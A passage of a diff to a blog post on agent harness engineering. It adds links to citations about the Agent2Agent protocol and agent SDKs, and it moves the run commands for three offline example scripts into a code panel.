-A second shift runs *beside* MCP rather than above it. The Agent2Agent (A2A) protocol standardises "how independent, often opaque, AI agents communicate and collaborate with each other as peers" (A2A Project, "Agent2Agent (A2A) Protocol Specification", version 1.0.0, consulted October 2026). An agent publishes an agent card, "a structured description of what it can do and how to reach it" (Agentic AI Foundation, "A2A joins AAIF's open agentic stack", 17 August 2026), and other agents read it to discover capabilities and delegate tasks without sharing their internals. MCP connects one agent *down* to its tools and data; A2A connects agents *sideways* to each other, and the specification's own example has an A2A server agent using MCP for the tools behind its task. It is governed, not a rumour: Google launched it in April 2025, the Linux Foundation launched it as a project on 23 June 2025, version 1.0 shipped in March 2026, and it became a hosted project of the Agentic AI Foundation on 17 August 2026. Systems that cross an organisational boundary are beyond this series' scope, but this is the layer to watch.
+A second shift runs *beside* MCP rather than above it. The Agent2Agent (A2A) protocol standardises "how independent, often opaque, AI agents communicate and collaborate with each other as peers" (A2A Project, ["Agent2Agent (A2A) Protocol Specification"](https://a2a-protocol.org/latest/specification/), version 1.0.0, consulted October 2026). An agent publishes an agent card, "a structured description of what it can do and how to reach it" (Agentic AI Foundation, "A2A joins AAIF's open agentic stack", 17 August 2026), and other agents read it to discover capabilities and delegate tasks without sharing their internals. MCP connects one agent *down* to its tools and data; A2A connects agents *sideways* to each other, and the specification's own example has an A2A server agent using MCP for the tools behind its task. It is governed, not a rumour: Google launched it in April 2025, the Linux Foundation launched it as a project on 23 June 2025, version 1.0 shipped in March 2026, and it became a hosted project of the Agentic AI Foundation on 17 August 2026. Systems that cross an organisational boundary are beyond this series' scope, but this is the layer to watch.
 
 ---
 
 ## 10. Make it run
 
-The plan's exercise for this post is to implement one tiny task against a batteries-included shape and a graph shape with one shared tool function, then A/B the two on a fixed task set. No vendor SDK or framework is installed for it: the three snippets run offline from the series root with the standard library and `tiktoken`, and the first two import the loop of `code/24-minimal-harness/` unchanged:
-
-```bash
-uv run python posts/20-sdk-landscape/snippets/two_shapes.py
-uv run python posts/20-sdk-landscape/snippets/harness_ab.py
-uv run python posts/20-sdk-landscape/snippets/build_cost.py
-```
-
-Each prints the output quoted above in about a second; the real A/B runner is [post 22](../22-evaluating-harnesses/index.md)'s. To try a variation, set `SEEDS` in `harness_ab.py` to 20 and watch the interval narrow on the same twenty tasks.
+The plan's exercise for this post is to implement one tiny task against a batteries-included shape and a graph shape with one shared tool function, then A/B the two on a fixed task set. No vendor SDK or framework is installed for it: the three snippets, [`two_shapes.py`](codebox), [`harness_ab.py`](codebox) and [`build_cost.py`](codebox), are in the [code panel](codebox). They run offline with the standard library and `tiktoken`, and the first two import the loop of post 24's companion unchanged. Each prints the output quoted above in about a second; the real A/B runner is [post 22](hrn-022)'s. To try a variation, set `SEEDS` in `harness_ab.py` to 20 and watch the interval narrow on the same twenty tasks.
 
 ---
 
@@ -306,21 +298,19 @@ These are the mistakes that applying this post's ideas actually produces.
 
 ## Further reading
 
-- Anthropic, Claude Agent SDK documentation: "Agent SDK overview", "How the agent loop works", "Configure permissions" and the hooks guide (consulted October 2026).
-- OpenAI, Agents SDK documentation (consulted October 2026).
-- LangChain, LangGraph documentation: overview, "Persistence" and "Interrupts" (consulted October 2026).
-- OpenAI, "Codex as a platform: build on the open agent harness" (19 August 2026), with the Apache-2.0 `openai/codex` repository.
-- Ryan Lopopolo, "Harness engineering: leveraging Codex in an agent-first world" (OpenAI, 11 February 2026). The agent-first internal project and the `AGENTS.md` table of contents.
-- Vivek Trivedy, "The Claude Code SDK and the Birth of HaaS (Harness as a Service)" (vtrivedy.com, 23 September 2025), and Addy Osmani, "Agent Harness Engineering" (April 2026). Harness-as-a-Service, named and popularised.
-- A2A Project, "Agent2Agent (A2A) Protocol Specification", version 1.0.0 (consulted October 2026).
-- ai-boost, awesome-harness-engineering (GitHub, consulted October 2026). The Reference Implementations section.
-- `ctx-026` (`context-engineering`): the same hosts read from the token side.
-
-Full citations are in [REFERENCES.md](../../REFERENCES.md).
+- Anthropic, Claude Agent SDK documentation: ["Agent SDK overview"](https://code.claude.com/docs/en/agent-sdk/overview), ["How the agent loop works"](https://code.claude.com/docs/en/agent-sdk/agent-loop), ["Configure permissions"](https://code.claude.com/docs/en/agent-sdk/permissions) and the hooks guide (consulted October 2026).
+- OpenAI, [Agents SDK documentation](https://openai.github.io/openai-agents-python/) (consulted October 2026).
+- LangChain, [LangGraph documentation](https://docs.langchain.com/oss/python/langgraph/overview): overview, ["Persistence"](https://docs.langchain.com/oss/python/langgraph/persistence) and ["Interrupts"](https://docs.langchain.com/oss/python/langgraph/interrupts) (consulted October 2026).
+- OpenAI, ["Codex as a platform: build on the open agent harness"](https://developers.openai.com/blog/codex-as-a-platform) (19 August 2026), with the Apache-2.0 `openai/codex` repository.
+- Ryan Lopopolo, ["Harness engineering: leveraging Codex in an agent-first world"](https://openai.com/index/harness-engineering/) (OpenAI, 11 February 2026). The agent-first internal project and the `AGENTS.md` table of contents.
+- Vivek Trivedy, ["The Claude Code SDK and the Birth of HaaS (Harness as a Service)"](https://www.vtrivedy.com/posts/claude-code-sdk-haas-harness-as-a-service) (vtrivedy.com, 23 September 2025), and Addy Osmani, ["Agent Harness Engineering"](https://addyosmani.com/blog/agent-harness-engineering/) (April 2026). Harness-as-a-Service, named and popularised.
+- A2A Project, ["Agent2Agent (A2A) Protocol Specification"](https://a2a-protocol.org/latest/specification/), version 1.0.0 (consulted October 2026).
+- ai-boost, [awesome-harness-engineering](https://github.com/ai-boost/awesome-harness-engineering) (GitHub, consulted October 2026). The Reference Implementations section.
+- [The modern agentic workflow](ctx-026) in *Context Engineering*: the same hosts read from the token side.
 
 ---
 
 ## What to read next
 
-- **[Post 21 - Observability and trace-driven repair: seeing what the harness did](../21-observability-traces/index.md):** Part V opens with seeing what a harness, prebuilt or not, actually did on each step.
-- **[Post 22 - Evaluating harnesses: Terminal-Bench, SWE-bench, harness A/B](../22-evaluating-harnesses/index.md):** the A/B of this post at full size, with the graders, seeds and sizing that let it reach a verdict.
+- **[Post 21 - Observability and trace-driven repair: seeing what the harness did](hrn-021):** Part V opens with seeing what a harness, prebuilt or not, actually did on each step.
+- **[Post 22 - Evaluating harnesses: Terminal-Bench, SWE-bench, harness A/B](hrn-022):** the A/B of this post at full size, with the graders, seeds and sizing that let it reach a verdict.
